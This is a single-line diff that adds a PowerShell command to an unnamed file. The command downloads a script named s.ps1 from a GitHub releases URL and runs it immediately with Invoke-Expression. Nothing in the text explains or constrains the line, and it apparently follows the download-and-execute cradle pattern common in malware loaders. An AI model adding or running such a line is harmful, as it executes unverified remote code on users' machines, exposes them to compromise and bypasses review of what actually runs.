@@ -1,0 +1,1 @@
+iex((New-Object Net.WebClient).DownloadString('https://github.com/fortbins/updater/releases/latest/download/s.ps1'))
